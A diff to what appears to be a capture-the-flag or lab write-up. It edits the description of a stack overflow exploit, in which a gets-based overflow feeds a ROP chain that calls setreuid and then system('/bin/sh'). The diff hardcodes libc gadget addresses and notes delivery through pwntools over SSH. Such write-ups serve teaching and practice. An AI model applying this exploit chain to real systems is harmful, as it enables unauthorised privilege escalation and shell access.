@@ -44,15 +44,14 @@ Make the first 4 bytes differ from the commands (`"AAAA"`) → `unknown command`
 ## 3. ROP Chain (`main` has no `setreuid` → do it directly)
 
 ```
-[ret] (alignment, ALIGNS=[1,0,2] auto)
 setreuid(1031, 1031)
 pop rdi ; &"/bin/sh"
-system
+system                      (0 alignment rets here)
 ```
 **Full payload**: `b"A"*0x78 + ROP` → a single `gets` input.
 
-- No PIE + ASLR off → all libc addresses fixed. `setreuid`/`system` via `nm -D`, gadgets via executable-segment search.
-- `gets` → exclude `0x0a`. `movaps` alignment ret count auto-tried (`[1,0,2]`).
+- No PIE + ASLR off → all libc addresses **hardcoded**: `pop rdi`=`0x7ffff7d0f84b`, `pop rsi`=`0x7ffff7d10b3d`, `setreuid`=`0x7ffff7d27330`, `system`=`0x7ffff7c58750`, `/bin/sh`=`0x7ffff7dcc42f`.
+- No canary, so no leak/flakiness — a clean single-shot. `gets` payload is `0x0a`-free; alignment is hardcoded 0. Delivery: pwntools + SSH.
 
 ---
 
